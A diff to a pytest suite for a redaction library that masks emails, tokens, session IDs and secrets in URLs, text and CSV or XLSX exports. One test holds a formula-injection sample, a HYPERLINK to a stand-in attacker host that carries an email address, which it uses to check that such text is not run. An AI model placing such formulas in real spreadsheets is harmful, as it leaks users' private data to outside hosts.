@@ -5,6 +5,7 @@ from __future__ import annotations
 import csv
 import io
 import json
+import time
 
 import pytest
 from openpyxl import Workbook, load_workbook
@@ -100,6 +101,7 @@ def test_query_shaped_words_in_prose_are_not_treated_as_attributes() -> None:
     ("text", "expected"),
     [
         ("Signed in as jane.doe+bank@example.co.uk", f"Signed in as {REDACTED_EMAIL}"),
+        ("To: jane@example.com+sam@example.org", f"To: {REDACTED_EMAIL}"),
         ("Call 555-123-4567.", f"Call {REDACTED_PHONE}."),
         ("Call (734) 555-0199 today", f"Call {REDACTED_PHONE} today"),
         ("SSN 123-45-6789", f"SSN {REDACTED_ID_NUMBER}"),
@@ -123,6 +125,7 @@ def test_bearer_token_and_header_values_are_redacted() -> None:
     assert jwt not in redact_text(f"Authorization: Bearer {jwt}")
     # A token that is not a JWT goes too, not only the word "Bearer".
     assert "abcdefghijklmnop" not in redact_text("Authorization: Bearer abcdefghijklmnop")
+    assert "abcdefghijklmnop" not in redact_text("https://a.example/code=Bearer abcdefghijklmnop")
     assert redact_text(f"token {jwt}") == f"token {REDACTED}"
     assert redact_text("password=hunter2") == f"password={REDACTED}"
 
@@ -169,15 +172,163 @@ def test_url_keeps_host_and_path_and_drops_secrets() -> None:
     )
 
 
-def test_harmless_url_keeps_its_exact_encoding() -> None:
-    url = "https://example.com/search?q=a%20b&page=2#results"
+@pytest.mark.parametrize(
+    ("route", "redacted"),
+    [
+        ("#/me?token=XYZ", "#/me?token=[redacted]"),
+        ("#/orders/123e4567-e89b-12d3-a456-426614174000?tab=2", "#/orders/[redacted ID]?tab=2"),
+        ("#/access_token=abc&state=1", "#/access_token=[redacted]&state=1"),
+        # A "?" inside a secret is a part of it (PR #99 review).
+        ("#token=first?second", "#token=[redacted]"),
+        ("#token=?second", "#token=[redacted]"),
+        ("#state=1?token=XYZ", "#state=1?token=[redacted]"),
+        ("#/me?token=first?second", "#/me?token=[redacted]"),
+        ("#/me?token=?second", "#/me?token=[redacted]"),
+        ("#/me?tab=1?token=first?second&x=2", "#/me?tab=1?token=[redacted]&x=2"),
+        ("#/help?", "#/help?"),
+        ("#!/cart?step=2", "#!/cart?step=2"),
+    ],
+)
+def test_a_route_after_the_hash_is_redacted_like_an_address(route: str, redacted: str) -> None:
+    """On some sites it is the page's address, with a path and values of its own."""
+    assert redact_url(f"https://example.com/app{route}") == f"https://example.com/app{redacted}"
+
+
+@pytest.mark.parametrize(
+    ("link", "redacted"),
+    [
+        # An address inside an address, as it is or encoded once or twice.
+        ("/login?next=/me?token=abc&x=1", "/login?next=/me?token=[redacted]&x=1"),
+        ("/login?next=%2Fme%3Ftoken%3Dabc&x=1", "/login?next=%2Fme%3Ftoken%3D[redacted]&x=1"),
+        ("/login?next=%252Fme%253Ftoken%253Dabc", "/login?next=%252Fme%253Ftoken%253D[redacted]"),
+        ("/login?next=%2Fme%3Ft%256Fken%3Dabc", "/login?next=%2Fme%3Ft%256Fken%3D[redacted]"),
+        ("/login?next=%2Fme%3Femail%3Djane%2540example.com", "/login?next=[redacted]"),
+        # An audio player on a real page. Only a part of its address is encoded.
+        (
+            "/player/?url=https%3A//api.example.com/tracks/1%3Fsecret_token%3Ds-aB1cD&color=f50",
+            "/player/?url=https%3A//api.example.com/tracks/1%3Fsecret_token%3D[redacted]&color=f50",
+        ),
+        ("/go?%2Fme%3Ftoken%3Dabc", "/go?%2Fme%3Ftoken%3D[redacted]"),
+        ("/go/%2Fme%3Ftoken%3Dabc/end", "/go/%2Fme%3Ftoken%3D[redacted]/end"),
+        ("/#/me%3Ftoken%3Dfirst?second", "/#/me%3Ftoken%3D[redacted]"),
+        # A user name and a password in the inner address.
+        ("/login?next=https://jane:abc@localhost/me", "/login?next=[redacted]"),
+        ("/login?next=https%3A%2F%2Fjane%3Aabc%40localhost%2Fme", "/login?next=[redacted]"),
+        ("/go/https://jane:a&b@localhost/me", "/go/https://[redacted]@localhost/me"),
+        ("/share/jane@example.com%2Fsam@example.org/end", "/share/[redacted email]/end"),
+        # A name after a second "#".
+        ("/#/callback#code=abc&state=1", "/#/callback#code=[redacted]&state=1"),
+        ("/#/callback?tab=1#token=a?b#c", "/#/callback?tab=1#token=[redacted]"),
+        # The session ID of a Java, a PHP and an ASP.NET site.
+        ("/page;jsessionid=0A1B?x=1", "/page;jsessionid=[redacted]?x=1"),
+        ("/page;JSESSIONID=0A1B.node1;v=2/edit#top", "/page;JSESSIONID=[redacted];v=2/edit#top"),
+        ("/page?jsessionid=0A1B&x=1", "/page?jsessionid=[redacted]&x=1"),
+        ("/index.php?PHPSESSID=0a1b", "/index.php?PHPSESSID=[redacted]"),
+        ("/default.aspx?ASP.NET_SessionId=abc", "/default.aspx?ASP.NET_SessionId=[redacted]"),
+    ],
+)
+def test_a_secret_is_redacted_wherever_its_name_stands(link: str, redacted: str) -> None:
+    for site in ("https://example.com", ""):
+        assert redact_url(f"{site}{link}") == f"{site}{redacted}"
+        assert redact_url(f"{site}{redacted}") == f"{site}{redacted}"
+
+
+@pytest.mark.parametrize(
+    "link",
+    [
+        "/search?q=a%20b&page=2#results",
+        "/page;v=2/edit;lang=en",
+        "/caf%C3%A9?q=caf%C3%A9+cr%C3%A8me&save=100%25",
+        "/login?next=https%3A%2F%2Fexample.com%2Fme%3Ftab%3D2",
+        # An image on a Rails site (Active Storage). Its codes are the image's
+        # address, not a secret.
+        "/rails/active_storage/representations/redirect/"
+        "eyJfcmFpbHMiOnsiZGF0YSI6MTIzLCJwdXIiOiJibG9iX2lkIn19--0123456789abcdef0123/"
+        "eyJfcmFpbHMiOnsiZGF0YSI6eyJmb3JtYXQiOiJ3ZWJwIn19fQ==--0123456789abcdef0123/photo.jpg",
+    ],
+)
+def test_harmless_url_keeps_its_exact_encoding(link: str) -> None:
+    url = f"https://example.com{link}"
     assert redact_url(url) == url
+
+
+def test_a_very_long_address_is_read_once() -> None:
+    """A page can have an address of any length, so none of these may take long."""
+    for link in (
+        "?x=" + "?" * 40_000,
+        "?x=%" + "25" * 40_000,
+        "?" + "a" * 80_000,
+        ";" * 80_000,
+        "?x=" + "ab.cd-" * 14_000 + "%2525",
+        "?x=" + "(" * 40_000 + ")" * 40_000,
+        "?" + "x=[redacted]&" * 6_000,
+        "?" + "token=(([redacted email]))&" * 3_000,
+        "?" + "token=abc&" * 8_000,
+    ):
+        started = time.perf_counter()
+        redact_url(f"https://example.com/{link}")
+        redact_text(f"See https://example.com/{link} for more.")
+        assert time.perf_counter() - started < 2
 
 
 def test_markdown_link_keeps_its_closing_bracket() -> None:
     assert redact_text("[page](https://example.com/p?token=abc)") == (
         "[page](https://example.com/p?token=[redacted])"
     )
+
+
+@pytest.mark.parametrize(
+    ("link", "redacted"),
+    [
+        ("/#/me?token=first?second(third)&tab=1", "/#/me?token=[redacted]&tab=1"),
+        ("/list?ids[]=1&ids[]=2&token=abc", "/list?ids[]=1&ids[]=2&token=[redacted]"),
+        ("/wiki/Page_(help)?token=abc", "/wiki/Page_(help)?token=[redacted]"),
+        ("/wiki/Page_(help_(v2))?token=a(b(c)d)e", "/wiki/Page_(help_(v2))?token=[redacted]"),
+        ("/me?token=first(second&tab=1", "/me?token=[redacted]&tab=1"),
+        ("/search?q=women's+health&token=abc", "/search?q=women's+health&token=[redacted]"),
+        ("/go(https://jane:a&b@localhost/me)?x=1", "/go(https://[redacted]@localhost/me)?x=1"),
+        ("/reset?token=???", "/reset?token=[redacted]"),
+        ("/wiki/Page_(help)#more", "/wiki/Page_(help)#more"),
+    ],
+)
+def test_brackets_and_quotes_inside_a_link_do_not_end_it(link: str, redacted: str) -> None:
+    """In a text too, where a link has no clear end (PR #112 review)."""
+    link, redacted = f"https://example.com{link}", f"https://example.com{redacted}"
+    assert redact_text(link) == redacted
+    assert redact_text(f"See {link} (or ask)") == f"See {redacted} (or ask)"
+    assert redact_text(f"[page]({link})") == f"[page]({redacted})"
+    exported = redact_export(f"page_url\n{link}\n", export_format="csv")
+    assert isinstance(exported, str)
+    assert list(csv.reader(io.StringIO(exported)))[1][0] == redacted
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "(see {})",
+        "[{}]",
+        "[{0}]({0})",
+        "* [a]({0}), [b]({0}): two links.",
+        "'{}'",
+        "<{}>",
+        'at "{}".',
+        "'Go to {}', it says.",
+    ],
+)
+def test_the_marks_around_a_link_stay(text: str) -> None:
+    link = "https://example.com/Page_(help)?tab=[1]&token="
+    assert redact_text(text.format(f"{link}abc")) == text.format(f"{link}[redacted]")
+
+
+def test_a_closing_bracket_ends_a_link_only_when_it_closes_one_before_it() -> None:
+    link, redacted = (
+        f"https://example.com/me?token={token}&tab=1" for token in ("a)b]c'd", "[redacted]")
+    )
+    assert redact_text(link) == redacted
+    assert redact_text(f"(Sign in.) See {link} (or ask).") == f"(Sign in.) See {redacted} (or ask)."
+    # A "]" does not close a "(", nor the other way round.
+    link = "https://example.com/me?ids[=1&token="
+    assert redact_text(f"(see {link}abc)") == f"(see {link}[redacted])"
 
 
 # --- Formats -------------------------------------------------------------------
@@ -444,6 +595,38 @@ def test_text_inside_a_formula_is_redacted_and_the_formula_kept() -> None:
     assert result["A3"].value == "=SUM(B1:B9)"
 
 
+def test_text_that_starts_with_an_equals_sign_stays_text() -> None:
+    """Scanned text such as a page title can start with "="; it must never run.
+
+    A renderer stores it as text (``its_review._put_text``). The redaction
+    pass used to decide by the first character, and openpyxl types a value
+    again when it is set, so text like this left the pass as a live formula
+    (found 2026-12-21, while building the LSA audit report).
+    """
+    workbook = Workbook()
+    sheet = workbook.active
+    assert sheet is not None
+    hostile = '=HYPERLINK("https://attacker.example/?to=jane@example.com","Open")'
+    sheet["A1"] = hostile
+    sheet["A1"].data_type = "s"
+    sheet["A2"] = "=1+1"
+    sheet["A2"].data_type = "s"
+    sheet["A3"] = "=SUM(B1:B9)"
+    buffer = io.BytesIO()
+    workbook.save(buffer)
+
+    redacted = redact_export(buffer.getvalue(), export_format="xlsx")
+
+    assert isinstance(redacted, bytes)
+    result = load_workbook(io.BytesIO(redacted))[workbook.sheetnames[0]]
+    assert result["A1"].data_type == "s"
+    assert result["A1"].value.startswith("=HYPERLINK(")
+    assert "jane@example.com" not in result["A1"].value
+    assert (result["A2"].data_type, result["A2"].value) == ("s", "=1+1")
+    # A real formula is still a formula.
+    assert (result["A3"].data_type, result["A3"].value) == ("f", "=SUM(B1:B9)")
+
+
 # --- PR #58 review: element locators are kept whole --------------------------------
 
 _LOCATOR = 'input[data-user="jane@example.com"]'
@@ -539,6 +722,7 @@ def test_workbook_keeps_a_recorded_locator_in_a_cell_of_several() -> None:
         'a[href="https://example.com/reset?token=abc123"]',
         'input[value="private note"]',
         "//input[@value='private note']",
+        "a:has-text('/people/jane%40example.com')",
     ],
 )
 def test_a_locator_quoting_any_kind_of_private_value_is_kept(locator: str) -> None:
@@ -552,14 +736,9 @@ def test_a_locator_quoting_any_kind_of_private_value_is_kept(locator: str) -> No
 
 
 def test_scan_locators_are_text_targets_not_structured_evidence() -> None:
-    class Finding:
-        def __init__(self, target_selector: str) -> None:
-            self.target_selector = target_selector
-
     structured = json.dumps({"type": "attribute", "name": "value", "value": "private_suffix"})
-    assert scan_locators(
-        [Finding(_LOCATOR), Finding('[data-user="x"]'), Finding(structured), Finding("")]
-    ) == frozenset({_LOCATOR, '[data-user="x"]'})
+    targets = [_LOCATOR, '[data-user="x"]', structured, ""]
+    assert scan_locators(targets) == {_LOCATOR, '[data-user="x"]'}
 
 
 # --- PR #58 review: structured evidence (JSON) -------------------------------------
